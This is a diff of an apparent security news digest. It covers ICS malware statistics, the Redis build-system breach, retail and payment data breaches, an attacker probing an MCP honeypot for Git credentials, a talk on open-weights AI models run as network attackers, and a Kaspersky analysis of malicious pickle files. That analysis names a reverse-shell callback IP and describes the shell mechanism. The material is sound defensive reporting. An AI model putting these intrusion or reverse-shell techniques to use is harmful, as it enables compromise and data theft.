-In Q3 2026, the percentage of ICS computers on which worms were blocked decreased to 1.37%. Regionally, it increased most in the Middle East (by 0.34 pp) and Southern Europe (by 0.27 pp).
-
-The Middle East saw the figure increase for the second consecutive quarter, reaching 2.45%. Among the selected industries in the region, the highest percentage of ICS computers on which worms were blocked was in building automation (3.44%). Over the quarter, values increased in all industries in the region except manufacturing.
-
-Southern Europe (1.33%) was seventh in the ranking of regions in terms of the percentage of ICS computers on which worms were blocked. This is the second highest value for the region since 2022, surpassed only by the Q4 2025 figure. Among the selected industries in the region, the highest percentages of ICS computers on which worms were blocked were in biometrics (4.43%) and building automation (2.34%). Figures increased in all industries over the quarter.
-
-Viruses
-
-In Q3 2026, the percentage of ICS computers on which viruses were blocked increased to 1.31%.
-
-The figures increased in nine regions, most of all in East Asia (by 0.20 pp). In this region, the percentage has increased for three consecutive quarters and reached 3.34%. This is the highest value since the beginning of 2023. Among the selected industries in East Asia, the highest percentage of ICS computers on which viruses were blocked was in construction (6.60%). Over the quarter, figures increased in all industries except engineering and ICS integration.
-
-Malware for AutoCAD
-
-In Q3 2026, the percentage of ICS computers on which malware for AutoCAD was blocked remained unchanged at 0.312%.
-
-Southeast Asia (1.888%) consistently leads the rankings for this metric by a wide margin. East Asia (1.182%) and Africa (0.885%) ranked second and third, respectively. The figures for other regions are significantly lower.
-
-Among the selected industries both globally and in Southeast Asia. The highest figure for malware for AutoCAD in Southeast Asia is in the construction industry (3.67%). This value is at least 2.6 times higher than in other industries.
-
-Main threat sources
-
-Of all the threat sources in Q3 2026, only email saw a slight increase in percentage.
-
-Percentage of ICS computers on which malicious objects from various sources were blocked
-
-Internet
-
-The percentage of ICS computers on which threats from the internet were blocked decreased to 7.15%, reaching its lowest level since 2022.
-
-Over the quarter, the percentage increased in 10 regions, most notably in East Asia (by 0.92 pp – to 7.24%).
-
-Among the selected industries in East Asia, the highest percentage of ICS computers on which threats from the internet were blocked was in the electric power industry (9.49%). Over the quarter, figures increased in all industries.
-
-Email
-
-The percentage of ICS computers on which email threats were blocked increased to 2.89%. The figure has increased for two consecutive quarters and reached its highest level in the last year.
-
-In Q3 2026, the percentage of ICS computers on which email threats were blocked increased in 10 regions, with the largest increases in Australia and New Zealand (by 0.26 pp – to 2.08%) and in North America (Canada) (by 0.25 pp – to 1.82%).
-
-Among the selected industries in Australia and New Zealand, the highest percentage of ICS computers on which email threats were blocked was in building automation (3.63%). Over the quarter, values increased in all industries except the electric power industry. In North America (Canada), the highest figure was in building automation (3.78%). Over the quarter, percentages increased the most in the construction and electric power industries.
-
-Removable media
-
-The percentage of ICS computers on which threats from removable media were blocked continued to decrease, reaching 0.18%, the lowest value for the period under review.
-
-Africa is the long-term leader of this rankings. Although the percentage of ICS computers on which threats from removable media were blocked is steadily decreasing in the region, the figure for Africa exceeds those for other regions by at least 2.4 times.
-
-Among the selected industries in Africa, the highest figure for threats from removable media was in the oil and gas industry (1.12%). Over the quarter, the percentages increased in the oil and gas and manufacturing industries.
-
-Network folders
-
-The percentage of ICS computers on which threats from network folders were blocked continued to decrease. In Q3 2026, it was the lowest for the period under review, at 0.022%.
-
-Over the quarter, the percentage of ICS computers on which threats from network folders were blocked increased most in East Asia (by 0.006 pp – to 0.116%). This region has traditionally led these rankings by a wide margin over other regions. Among the selected industries in the region, the highest rate of threats from network folders was in the manufacturing industry (0.258%).
-
-For more information on industrial threats, see the full version of the report.
-
-### [From Edge Device to Backdoor: Inside a Multi-Architecture VShell Campaign](https://feeds.fortinet.com/~/977269583/0/fortinet/blog/threat-research~From-Edge-Device-to-Backdoor-Inside-a-MultiArchitecture-VShell-Campaign)
-2026-12-17 · Fortinet Threat Research · Secureworks
+### [From Edge Device to Backdoor: Inside a Multi-Architecture VShell Campaign](https://feeds.fortinet.com/~/977269583/0/fortinet/blogs~From-Edge-Device-to-Backdoor-Inside-a-MultiArchitecture-VShell-Campaign)
+2026-12-17 · Fortinet Blog · Secureworks
 Evidence: first-party · 2 sources · full text
 
 > FortiGuard Labs provides an IPS signature against attacks exploiting the following vulnerabilities: CVE-2018-14558: 49352 Tenda
@@ -22639,46 +20925,8 @@ Files
 
 04b30666c874f522bd1af91deef2b19a4dba7f1ed55ae1a9546b6c2f2fdac7b3 937ad04de87892a1956cee1bb22beddb810740978308f8a1b7d8e5c2f810812c 8996ab82a143d5847bc314b602fe1b43017f292ff9e547e025758f2c99eec678 2a9b7177b71e68e0e37ab4b981844744e468a06c83e0112139207e112a89ef58 aef6249d5e30a2ecbac3ae595ad44f405d3ecafbbd2dd8683a5cbe69efc23fdd
 
-### [Redis Swaps Signing Key After Attack on Its Build Systems](https://www.infosecurity-magazine.com/news/redis-signing-key-build-systems/)
-2026-12-17 · Infosecurity Magazine
-Evidence: press · single source · full text
-
-> Redis has replaced its package signing key after an attacker ran unauthorized code on its build systems, leaked credentials and copied backups from 26 customer databases
-
-Redis has replaced its package signing key after an attacker ran unauthorized code on its build systems, leaked credentials and copied backups from 26 customer databases.
-
-Redis, the open source, in-memory, NoSQL data store, disclosed the breach in a statement on December 16, the same day Aikido Security spotted the activity and alerted the company.
-
-The intrusion began on December 13, when the attacker broke into a system Redis uses to track software test results and later read credentials stored there with a compromised key. The next day, compromised GitHub tokens let the attacker push malicious workflows into Redis repositories, public and internal.
-
-From Test Results to Build Systems
-
-Redis said the workflows were built to leak credentials into job logs or into files pushed to short-lived branches. It confirmed they ran inside its internal repositories, exposing a small number of credentials.
-
-Aikido Security said the affected repositories included RediSearch, RedisJSON and RedisTimeSeries. Redis switched off GitHub Actions in the nine public repositories holding malicious workflows and, by December 15, across 208 repositories.
-
-The cybersecurity firm added that any CI/CD secret the workflows could reach may have been exposed, including AWS keys, private keys for GitHub Apps, a package publishing token and API keys for AI services. Redis said it had rotated at-risk credentials and issued new keys for three GitHub Apps used in releases.
-
-According to Redis, the attacker took 8.4 MB of backups belonging to 26 entry-level databases, no other tier was affected and every affected owner had been contacted. The attacker also read files in Redis's software distribution storage, though Redis's audit records showed nothing written or deleted.
-
-Read more on CI/CD attacks: HashiCorp CI Breach Exposes Signing Keys for Terraform and Vault
-
-New Keys and a Review of Releases
-
-Redis replaced its old open-source signing key with separate APT and RPM keys and re-signed its current RPM packages and APT metadata.
-
-The company said its review had so far found no confirmed tampering with any package or container image and was continuing. It added that its official client libraries were unaffected.
-
-The malicious workflow never reached Redis's Cloud Terraform provider repository, Redis said, but it was still verifying version 2.21.0, published on December 14.
-
-It told package repository users to swap in the new signing key before their next upgrade and keep signature checks on.
-
-Aikido Security advised pausing automatic Redis upgrades and staying on releases from before December 14 until Redis completed its release checks and APT key rotation.
-
-Redis was also moving signature generation into AWS Key Management Service, which it said "keeps the private signing keys out of GitHub Actions."
-
-### [From Edge Device to Backdoor: Inside a Multi-Architecture VShell Campaign](https://feeds.fortinet.com/~/977269583/0/fortinet/blogs~From-Edge-Device-to-Backdoor-Inside-a-MultiArchitecture-VShell-Campaign)
-2026-12-17 · Fortinet Blog · Secureworks
+### [From Edge Device to Backdoor: Inside a Multi-Architecture VShell Campaign](https://feeds.fortinet.com/~/977269583/0/fortinet/blog/threat-research~From-Edge-Device-to-Backdoor-Inside-a-MultiArchitecture-VShell-Campaign)
+2026-12-17 · Fortinet Threat Research · Secureworks
 Evidence: first-party · 2 sources · full text
 
 > FortiGuard Labs provides an IPS signature against attacks exploiting the following vulnerabilities: CVE-2018-14558: 49352 Tenda
@@ -23041,14 +21289,6 @@ This gives defenders an opportunity, the researchers say, to focus on using AI-a
 
 “It’s going to be more challenging for us as researchers to find some of this stuff. A lot of what we have benefited from are notifications like those from Apple that they started in 2021,” Scott-Railton says. “If this activity is passing across random apps that don’t have that degree of vigilance and monitoring going on but are still widely used, we will have less visibility.”
 
-### [Hackers net Liverpool FC fans' personal data in Yotpo break-in](https://www.theregister.com/security/2026/12/17/hackers-net-liverpool-fc-fans-personal-data-in-yotpo-break-in/5317253)
-2026-12-17 · The Register Security
-Evidence: press · single source · full text
-
-> Liverpool, meanwhile, is far from the first European football club to find itself dealing with the fallout from a cyberattack
-
-Liverpool FC fans have something other than their team's performance to worry about this Christmas after cybercrooks helped themselves to personal data held by one of the club's suppliers. In a data breach notification published this week, the club confirmed that an unauthorized third party accessed and downloaded data held by Yotpo, an e-commerce platform Liverpool and thousands of other businesses use for customer reviews and related services. The data potentially exposed includes supporters' names, email addresses, telephone numbers, postal addresses, and, in some cases, details of previous orders and products purchased. "Importantly, Yotpo did not have access to Liverpool FC supporters' or customers' passwords, payment card details or bank details," the club said. "We can therefore reassure you that none of this information was exposed as part of this incident." It's not just football fans who have been caught up in the breach. The All England Lawn Tennis Club (AELTC), which runs Wimbledon, told The Register that Yotpo informed it of an intrusion on December 12 and that it has since stopped sharing customer data with the company. "We use Yotpo to support product review communications following purchases from The Wimbledon Shop and share certain customer information with it for this purpose," an AELTC spokesperson said. "Yotpo's investigation is ongoing and we are working with them to further understand the incident." The AELTC said its own systems were unaffected and that it had written to customers who had previously made purchases from its online shop. The club also confirmed to The Register that it had reported the incident to the UK's Information Commissioner's Office (ICO), but did not say how many customers were affected. The Yotpo breach has also affected retailers in Australia, Finland, Ireland, the UK, and the US, with American bookseller Barnes & Noble warning customers earlier this week that names, email addresses, and some telephone numbers had been exposed. Yotpo, which says it serves some 35,000 merchants worldwide, first alerted customers on December 10 after receiving claims that a third party had accessed its data, which its investigation subsequently confirmed. Two days later, the company sent affected merchants reports detailing which of their stores were impacted, along with lists of affected shoppers. The company has enlisted incident response outfit Code Blue to investigate the intrusion and says external cybersecurity specialists confirmed on Monday that the unauthorized access had been contained. However, it appears the perpetrators have been doing some outreach of their own. "Some merchants have told us they received messages from this third party," Yotpo CEO and co-founder Tomer Tagrin said, advising customers not to respond to the messages or open any attachments. Yotpo hasn't said what the messages contain or whether the company or any of its customers have received ransom demands. It's also advising all customers to rotate their Yotpo API keys as a precaution, though it hasn't said whether any credentials were compromised. The Register contacted Yotpo and Liverpool FC for more information, but did not receive a response. Football and tennis fans aren't the only shoppers being warned to watch out for scammers in the run-up to Christmas. As The Register reported on Wednesday, The Range, Homebase, and Wilko have also been notifying customers of a data breach. Liverpool, meanwhile, is far from the first European football club to find itself dealing with the fallout from a cyberattack. Dutch side Ajax suffered a security breach earlier this year that allowed hackers to transfer match tickets and lift stadium bans, while Italian club Bologna FC was targeted by the RansomHub ransomware gang in 2024.®
-
 ### [N0n Group Makes Up Quarter of Ransomware Attacks in November](https://www.infosecurity-magazine.com/news/n0n-ransomware-attacks-november/)
 2026-12-17 · Infosecurity Magazine
 Evidence: press · single source · full text
@@ -23160,18 +21400,6 @@ MCP handshake and Git harvesting
 On October 17, the attacker opened a session with the honeypot’s MCP interface by sending a standard JSON-RPC initialize request. The request declared protocol version 2025-06-18 and identified the client as “mooncrack”, version 1.0. This is the same name as the sk-mooncrack token sprayed on October 11, which suggests that the name Mooncrack comes from the attacker’s own tooling. A well-formed handshake would also be consistent with tooling that speaks like MCP natively, rather than one that simply posts payloads at MCP endpoints.
 
 Starting about 10 minutes after the handshake, the attacker began requesting /.git/config at a median interval of 44 minutes, or 32 to 33 requests a day, for a total of 399 requests. The targeted file can reveal a repository’s remote addresses and any credentials embedded in them, such as GitHub personal access tokens. The regular spacing is consistent with the scheduled scanning seen on October 15 and 16 and points to automated collection.
-
-### [Kids' card details caught up in HyperJar payment processor breach](https://www.theregister.com/security/2026/12/17/kids-card-details-caught-up-in-hyperjar-payment-processor-breach/5317049)
-2026-12-17 · The Register Security
-Evidence: press · single source · full text
-
-> This week, Spanish electronic payment platform Redsys also disclosed a cyberattack, which it first spotted on November 30
-
-HyperJar has warned customers that a breach at its third-party card processor exposed personal information and card details belonging to adults and children. The prepaid card provider, which offers cards for under-16s linked to a parent's account, notified all customers on December 14 but has not disclosed how many were affected. HyperJar says its own systems were not breached. Parents whose children's data was accessed have been notified. HyperJar told The Register the exposed information included names, home and email addresses, telephone numbers, and "some card details." The company says it has found no evidence that CVVs or PINs were accessed. Affected customers who contacted us with copies of the email notification they received from the company confirmed that the card details include the card number and expiry date. The email also confirmed that the same personal data points were exposed for both parents and children. "Importantly, your child's date of birth was not accessed, so their data cannot be identified as belonging to a child," the email stated. The unidentified payment processor informed HyperJar of the breach on December 12, at which point the prepaid card provider temporarily halted card payments and transfers before notifying customers on December 14. In its statement, HyperJar said account transfers and chip-and-PIN payments are now re-enabled, as is in-store Apple Pay and Google Pay functionality. Online purchases will return, but HyperJar did not specify when. The company also said that it has no evidence to suggest that accounts were accessed or fraudulent transactions were authorized on customers' cards. "Money in HyperJar accounts is held with a regulated e-money company and is unaffected," it said. "Any unauthorized payments made on a customer card are refunded in full. "We appreciate that this has impacted some customers' ability to use their cards and move money and we apologise for the concern and inconvenience this has caused. "HyperJar customers have been emailed with information about what has happened and advice on spotting phishing and other scams." It warned customers to be wary of suspicious communications requesting more details from account holders, including children, and advised parents to educate their kids on the risks of phishing. HyperJar declined to identify the breached payment processor that exposed the data, but it's not the first organization in the past week to be affected by similar incidents. Three airlines disclosed data breaches on December 11, owing to a break-in at payment provider APEXX. Ryanair was the worst affected, with around 500,000 customers' data exposed, followed by Jet2 with 75,000. The breach nicked Virgin Atlantic too, although only around 100 fliers had their information compromised. This week, Spanish electronic payment platform Redsys also disclosed a cyberattack, which it first spotted on November 30. Responsible for handling around 21.55 billion transactions per year, Redsys is Spain's primary payment processor. Local media reported that the attack affected roughly 500,000 payment cards – 397,000 domestic and 103,000 international. In its December 14 disclosure, Redsys said it had detected no fraudulent activity resulting from the incident. Separately, El Confidencial reported that fraudulent payment attempts worth €200 million to €300 million had been detected and blocked. ®
-
-### [2027: WWT Moves to Turn Kogi East’s 1,137 Polling Units for Tinubu, Unveils ‘Mouth-to-Mouth’ Campaign](https://news.google.com/rss/articles/CBMivAFBVV95cUxQM2hNUnAxbmlYM29DM2lrTTBlekQ1enkzVTRSMzVFX19VUFR3TVBIUXBMV0lxYm5iWnJfaUtjel9ndUgxX3FGQzM4YWFHNTlyMk9ZdUtnTG1uV1d4cWdfQ1hoS3M1REtwbmZ2eU9TWTN3VVhObktUeWgyc0dkWjZwMXNtUUZtNzZ0WC1rM29KeUNWcGkxM2hCMnV0VGZPV3NZbXNiaWV3eElpV1ZFVUMtREpBVVRQZVBqd29JTw?oc=5)
-2026-12-17 · Google News: WWT · WWT
-Evidence: aggregator · aggregator only · no text
 
 ### [Smashing Security podcast #497: How Tetris and Frogger can slow down an AI hacker](https://grahamcluley.com/smashing-security-podcast-497/)
 2026-12-17 · Graham Cluley
@@ -24167,14 +22395,6 @@ Can AI alone stop phishing attacks? AI automation can help security teams detect
 2026-12-17 · Dark Reading
 Evidence: press · 2 sources · no text
 
-### [Redis recovering after attackers creamed creds, boosted backups](https://www.theregister.com/security/2026/12/17/redis-recovering-after-attackers-creamed-creds-boosted-backups/5317186)
-2026-12-17 · The Register Security
-Evidence: press · single source · full text
-
-> Database developer and host Redis has revealed attackers made off with backup data belonging to 26 users, after first stealing credentials and doing nasty things inside some of...
-
-Database developer and host Redis has revealed attackers made off with backup data belonging to 26 users, after first stealing credentials and doing nasty things inside some of its GitHub repositories. The company’s incident report, penned by CISO Riaz Lakhani, recounts how on December 13 an attacker “gained access to a service we use to manage software test results.” “Later that day, the attacker used a compromised access key to read stored credentials,” he added. On December 14, the miscreant used GitHub Actions to run unauthorized code on Redis build and test systems and used compromised GitHub tokens to add malicious workflows to public and internal Redis repositories. Nine of those repos were public and Redis says they “include projects that provide Redis Search, RedisJSON, and Redis Time Series features in Redis 8 and Redis Stack.” “The workflows were designed to expose credentials through job logs or files committed to temporary branches.” They also “exposed credentials in job output and, in some repositories, wrote them to files,” Redis revealed. The attacker also “read files in storage we use to distribute Redis Software.” Redis found “no writes or deletions.” Along the way, Redis found the raiders “retrieved 8.4 MB of backup data from a small set of 26 entry-level Redis databases purchased through third-party services in Redis-managed storage.” Security vendor Aikido summarized the attack as follows: “In the public repos, the workflows had access to every CI/CD secret available to them, including AWS and EC2 keys, GitHub App private keys, a crates.io publish token for the jsonpath_rs crate, and AI API keys.” Redis has now replaced the Open Source Redis signing key and created separate signing keys for APT. It’s also revoked the compromised GitHub tokens and has begun rotating the Redis APT repository signing key. “We are improving our security posture further by generating signatures in AWS Key Management Service (AWS KMS), which keeps the private signing keys out of GitHub Actions,” Lakhani wrote. The good-ish news is that Redis hasn’t spotted any tampering with its Redis packages or container images, but it’s still reviewing releases. Aikido advises users to “keep automatic upgrades of Redis software suspended and stay pinned to versions released before 14 December.” The incident has created extra work for users who install or update Redis from packages.redis.io. The company says they’ll need to remove the old key and configure the replacement before future installs or updates. The company hasn’t offered any info about the attackers and whether they are humans or agents, or how they made their initial intrusion. ®
-
 ### [CERT-In named an AI attacker. Here is what it does before the money moves. by Lucie Cardiet](https://www.vectra.ai/blog/cert-in-named-an-ai-attacker-here-is-what-it-does-before-the-money-moves)
 2026-12-17 · Vectra AI Blog · Vectra AI
 Evidence: first-party · single source · full text
@@ -24987,8 +23207,36 @@ StepSecurity's broader advice was to "treat logs of public repositories as publi
 2026-12-16 · Proofpoint Blog · Proofpoint
 Evidence: first-party · 2 sources · no text
 
+### [LABScon26 Replay | Cybermaxxing Models: Why Flexing Offensive Muscles Teaches Us How To Defend In The Age Of AI](https://www.sentinelone.com/labs/labscon26-replay-cybermaxxing-models-why-flexing-offensive-muscles-teaches-us-how-to-defend-in-the-age-of-ai/)
+2026-12-16 · SentinelLabs · SentinelOne
+Evidence: first-party · single source · full text
+
+> Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach...
+
+In this LABScon 26 presentation, Dreadnode's Martin Wendiggensen asks what the AI threat to defenders realistically looks like. Lab announcements and benchmarks, he argues, measure what a model could do at its best, and treating that potential as the expected threat skews defenders' threat models.
+
+A threat actor running campaigns for volume has reasons to avoid frontier models altogether, since lab guardrails degrade the output and lab threat intelligence teams are watching. The more economical choice is the least capable open-weights model that still gets the job done.
+
+Using speed, scale and proliferation as his lens, Martin and his Dreadnode colleagues used leading open-weights models, including DeepSeek and Kimi, to drive agentic attackers against a simulated Windows enterprise network. He looks at which of the environment's vulnerabilities the models exploit and what their activity looks like from the defender's side.
+
+Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach costs in preparation and expertise.
+
+The talk closes on defence as Martin describes pitting attacking and defending models against each other in the same environment. With the ground truth from each side used to score the other, the simulation offers a way to produce hard-to-come-by blue team training data. Dreadnode has open-sourced the environment as DreadGOAD, a fork of the Game of Active Directory (GOAD) lab, alongside the Ares agent platform.
+
+This talk speaks to red and blue teamers, defenders preparing for AI-driven intrusions, and researchers tracking the proliferation of AI offensive capability. Interested viewers will come away with a clearer picture of what open-weights attackers do on an enterprise network, and the tools to test that against their own.
+
+About the Author
+
+Martin Wendiggensen is an AI Research Scientist at Dreadnode and PhD candidate at Johns Hopkins AIST. His research focuses on how AI is shifting the Cybersecurity Offensive-Defensive Balance. He has conducted research at NATO as well as the University of Mannheim and specialized in leveraging High Performance Computing for applied research on AI capabilities at Hopkins. Currently, he is a visiting researcher at ETH Zurich and writes a twice-monthly column explaining the technology of AI to a general audience for one of Europe’s largest newspapers.
+
+About LABScon
+
+This presentation was featured live at LABScon 2026, an immersive 3-day conference bringing together the world’s top cybersecurity minds, hosted by SentinelOne’s research arm, SentinelLABS.
+
+Keep up with all the latest on LABScon here.
+
 ### [You can't leak an OIDC token your Worker never sees: OIDC bindings for Workers](https://blog.cloudflare.com/oidc-workers-bindings/)
-2026-12-16 · Cloudflare Blog · Cloudflare
+2026-12-16 · Cloudflare Security · Cloudflare
 Evidence: first-party · single source · full text
 
 > If either token leaks, an attacker may be able to use it before it expires
@@ -25149,34 +23397,6 @@ The federated_credentials and oidc_tokens bindings are in open beta. The Cloudfl
 
 We’d love to hear which providers you want us to add built-in support for next. Tell us on X, and follow @cloudflaredev. We want to do everything possible to let developers building on Cloudflare replace the need for static API keys.
 
-### [LABScon26 Replay | Cybermaxxing Models: Why Flexing Offensive Muscles Teaches Us How To Defend In The Age Of AI](https://www.sentinelone.com/labs/labscon26-replay-cybermaxxing-models-why-flexing-offensive-muscles-teaches-us-how-to-defend-in-the-age-of-ai/)
-2026-12-16 · SentinelLabs · SentinelOne
-Evidence: first-party · single source · full text
-
-> Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach...
-
-In this LABScon 26 presentation, Dreadnode's Martin Wendiggensen asks what the AI threat to defenders realistically looks like. Lab announcements and benchmarks, he argues, measure what a model could do at its best, and treating that potential as the expected threat skews defenders' threat models.
-
-A threat actor running campaigns for volume has reasons to avoid frontier models altogether, since lab guardrails degrade the output and lab threat intelligence teams are watching. The more economical choice is the least capable open-weights model that still gets the job done.
-
-Using speed, scale and proliferation as his lens, Martin and his Dreadnode colleagues used leading open-weights models, including DeepSeek and Kimi, to drive agentic attackers against a simulated Windows enterprise network. He looks at which of the environment's vulnerabilities the models exploit and what their activity looks like from the defender's side.
-
-Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach costs in preparation and expertise.
-
-The talk closes on defence as Martin describes pitting attacking and defending models against each other in the same environment. With the ground truth from each side used to score the other, the simulation offers a way to produce hard-to-come-by blue team training data. Dreadnode has open-sourced the environment as DreadGOAD, a fork of the Game of Active Directory (GOAD) lab, alongside the Ares agent platform.
-
-This talk speaks to red and blue teamers, defenders preparing for AI-driven intrusions, and researchers tracking the proliferation of AI offensive capability. Interested viewers will come away with a clearer picture of what open-weights attackers do on an enterprise network, and the tools to test that against their own.
-
-About the Author
-
-Martin Wendiggensen is an AI Research Scientist at Dreadnode and PhD candidate at Johns Hopkins AIST. His research focuses on how AI is shifting the Cybersecurity Offensive-Defensive Balance. He has conducted research at NATO as well as the University of Mannheim and specialized in leveraging High Performance Computing for applied research on AI capabilities at Hopkins. Currently, he is a visiting researcher at ETH Zurich and writes a twice-monthly column explaining the technology of AI to a general audience for one of Europe’s largest newspapers.
-
-About LABScon
-
-This presentation was featured live at LABScon 2026, an immersive 3-day conference bringing together the world’s top cybersecurity minds, hosted by SentinelOne’s research arm, SentinelLABS.
-
-Keep up with all the latest on LABScon here.
-
 ### [UK Retailers Hit by Wave of Cyber Incidents Ahead of Christmas](https://www.infosecurity-magazine.com/news/retailers-cyber-incidents-christmas/)
 2026-12-16 · Infosecurity Magazine
 Evidence: press · single source · full text
@@ -25331,14 +23551,6 @@ Obviously, the practitioners are going to get it. They are going to take in all 
 
 Want to see more? Watch the full interview, and don’t forget to subscribe to our YouTube channel for future episodes of Humans of Talos.
 
-### [Downing Street's 'first' Russian cyberattack claim needs some explaining](https://www.theregister.com/security/2026/12/16/downing-streets-first-russian-cyberattack-claim-needs-some-explaining/5316656)
-2026-12-16 · The Register Security
-Evidence: press · single source · full text
-
-> The same must be true for the NCSC's founding chief exec, Ciaran Martin, who around the same time said Russia had launched attacks on the UK media, telecoms companies, and the...
-
-Downing Street has described a Russian cyberattack on Britain's energy sector as the first of its kind – leaving an awkward question about the previous Russian intrusions the government itself has publicly documented. The UK and Poland announced the attribution on Monday. Downing Street described it as "the first-known offensive cyber-attack against Britain by the Russian state." The announcement did not identify the target organization in the UK's energy sector, and assured the public that the impact was "limited," and in no way threatened the country's energy supply. Burnham said the FSB's Center 16 offensive cyber unit was "almost certainly" responsible for the attack, the same outfit that carried out an attack on Poland's energy grid last year – an incident the UK and EU formally attributed to Russia. "Russian aggression doesn't stop at Ukraine's borders," said Burnham as he arrived for the G20 summit this week. "This cyberattack on our energy sector shows the lengths the Kremlin is willing to go to. "We will not tolerate state-backed attacks on our critical infrastructure or on our allies. "Today I'm making it clear that we can see exactly what Russia is doing, and we are working with our allies here in Miami and beyond to ensure it pays a price." The announcement was accompanied by UK sanctions [PDF] on FSB Center 16. Downing Street's "first-known" framing is difficult to reconcile with previous official accounts without a clearer explanation of what makes this attack different. This is not the first Russian cyber activity against British targets that the UK has publicly attributed to Moscow. The possible distinction lies in Downing Street's use of "offensive" – whether it means an operation intended to disrupt systems, rather than steal information or establish access. The announcement does not explain. "Russia's FSB Centre 16 almost certainly behind an offensive cyber-attack targeting Britain’s energy sector in June, the first known of its kind by the Russian state against the UK " Downing Street said. A familiar foe If this was indeed a novel case, as Number 10 said, former foreign secretary Boris Johnson must have been referring to different types of cyberattack when he said the UK was prepared to retaliate against Russia nearly a decade ago. The same must be true for the NCSC's founding chief exec, Ciaran Martin, who around the same time said Russia had launched attacks on the UK media, telecoms companies, and the energy sector. A government factsheet first published in 2022 and updated in 2023 explicitly attributes malicious cyber activity against UK companies associated with the energy sector in April 2017 to FSB Center 16. In that case, it must have been a different Russia, or a different energy sector, then? Nor were previous Russian operations entirely without destructive consequences in Britain. In 2018, the government publicly attributed NotPetya to the Russian military and confirmed that it had affected UK companies. Its primary targets were in Ukraine, however – another possible distinction from an attack directed specifically at Britain. There is no doubt among those in cybersecurity circles that Russia has previously launched cyberattacks on UK targets, including critical national infrastructure. Since at least 2020, when it was first avowed, the UK's National Cyber Force, its secretive offensive cyber unit, has been tasked with countering cyber threats in the UK. It does not publicly reveal anything about its capabilities or much at all about past operations, but it seems likely that Russia's activity in cyberspace comprises a sizable body of the work undertaken by its staff. You don't send experts plucked from British intelligence and the military to a dedicated cyber unit not to deal with the work of a country that "currently represents the most audacious cyber threat to the UK," as the NCSC recently put it. Indeed, it would be foolish to assume that the UK has only now been added as a strategic priority for Russia's cyber soldiers, when in recent years Moscow has been officially fingered for various high-profile attacks on its allies. From the 2016 US election and NotPetya, to water facilities in the US and EU, and as mentioned again this week, the attack on Poland's power grid in 2025, Russia is a highly active offensive cyber operator. Even more recently, and a month after the nondescript attack on the energy sector, the UK unveiled sanctions against 24 individuals and entities thought to be behind destructive cyber and hybrid operations executed on behalf of Russia's intelligence services. The UK government did not respond to our requests for clarification on what aspect of Russia's June cyberattack on the energy sector distinguished it from those previously disclosed by British officials. Responding to Burnham's announcement on Monday, the Russian Embassy in London denied Moscow's involvement in the attacks, describing the claims as "groundless," and the UK's timing of the announcement as "yet another unfriendly step." ®
-
 ### [Nine in 10 Companies Report a Printer Compromise](https://www.infosecurity-magazine.com/news/nine-10-companies-report-printer/)
 2026-12-16 · Infosecurity Magazine
 Evidence: press · single source · full text
@@ -25423,212 +23635,6 @@ If AI-assisted discovery is behind these increases in small code exploit hacks, 
 
 “Hardware-backed signing and stronger identity checks for staff and developers with privileged access can make those compromises harder. Withdrawal limits and independent approvals for large transfers can cap losses if attackers gain access.”
 
-### [Pickle attacks: how threat actors use AI models and PyInstaller for stealthy code execution](https://securelist.com/python-pickle-exploitation/122317/)
-2026-12-16 · Securelist (Kaspersky) · Kaspersky
-Evidence: first-party · single source · full text
-
-> First, pickle is part of Python’s standard library, so developers don’t need to add third-party dependencies, and integrating it into any project is straightforward
-
-The pickle serialization format is popular with Python developers for good reason. First, pickle is part of Python’s standard library, so developers don’t need to add third-party dependencies, and integrating it into any project is straightforward. It can also serialize virtually any object in a Python application: from simple numbers and strings to complex custom classes, abstract syntax trees, and graphs. That versatility makes pickle useful for quickly saving intermediate results, caching data, and sharing state across processes and machines.
-
-Under the hood, pickle uses a stack machine. It writes a sequence of instructions, or operations, to a file. During deserialization, those instructions are executed to reconstruct the original objects in memory. Each instruction specifies an action, such as creating an object, setting a reference, or calling a method. This lets pickle rebuild even Python’s most exotic dynamic constructs without an explicit data schema.
-
-But that flexibility and power come with a serious security risk. The instructions in a pickle file can include calls to arbitrary code, which makes loading the file a potential attack vector. An attacker who can plant a malicious pickle file can make the program run an arbitrary Python script and gain access to the file system, the network, or other sensitive resources. That’s why the official Python documentation strongly advises using pickle only in fully trusted environments.
-
-In this article, we look at several malicious pickle files we found in the wild.
-
-Reverse shells in AI models
-
-On Hugging Face, which hosts both large enterprise solutions and models built by individual users, you can find models that look legitimate, but when one is loaded into memory, the pickle module runs a malicious script. The script connects to the attacker’s remote server and turns the victim’s computer into part of a botnet or a tool for harvesting sensitive data and spying.
-
-One example is an infected model we found (MD5: 24299F5060A6236FF88AB2057F37CCAE, archive name: star23-baller13.tar.gz). A brief investigation led us to the model’s author, star23, on Hugging Face.
-
-The model is tiny: it has fewer than 10,000 parameters, most likely filled with random data to mimic a legitimate structure. Like most PyTorch models, it comes as an archive – in this case, a gzip-compressed TAR file. When we unpacked it, one file stood out: data.pkl.
-
-Model structure
-
-Python’s built-in pickletools module shows what happens when data.pkl is deserialized: the malicious string is pushed onto the stack first and immediately executed by builtins.exec.
-
-Instructions containing the malicious script in data.pkl
-
-After extracting and decoding the malicious string, we found that the script connects to 136.243.156.120[:]53252 and passes any commands it receives from that address to a shell, which runs them on the victim’s device.
-
-Malicious script found in data.pkl
-
-In Unix-like systems, the script opens a socket connection and then uses os.dup2 to redirect all commands from the server directly to the sh shell it starts by calling pty.spawn. In Windows, the script does much the same using the subprocess library and two helper functions, s2p and p2s, which pipe data into the powershell.exe process it launches.
-
-A review of the author’s other uploads showed they were similarly infected. Our products detect all of these samples, including the one analyzed above, as Trojan.Python.Agent.gen.
-
-Shellcode in PyInstaller files
-
-PyInstaller is a practical, widely used tool that turns a standard Python script into a standalone executable. It lets the developer bundle everything the application needs into a single package: not just the source code but also the Python interpreter, all dependencies, and third-party libraries. Companies typically use this tool to package their Python applications for distribution in a more familiar format.
-
-As with pickle, though, attackers can use PyInstaller to build malicious executables, where the same method works just as well. A packaged script may hide malicious code, including code in pickle format, that runs automatically at launch and infects the victim’s device.
-
-For example, a useful utility or game from an unverified source may turn out to be infected, like the sample (MD5: 78AED7B0705EE345F927D96F0E2C6F81) which we’ll examine next. Unpacking reveals the file cs.pyc, which contains the malicious payload.
-
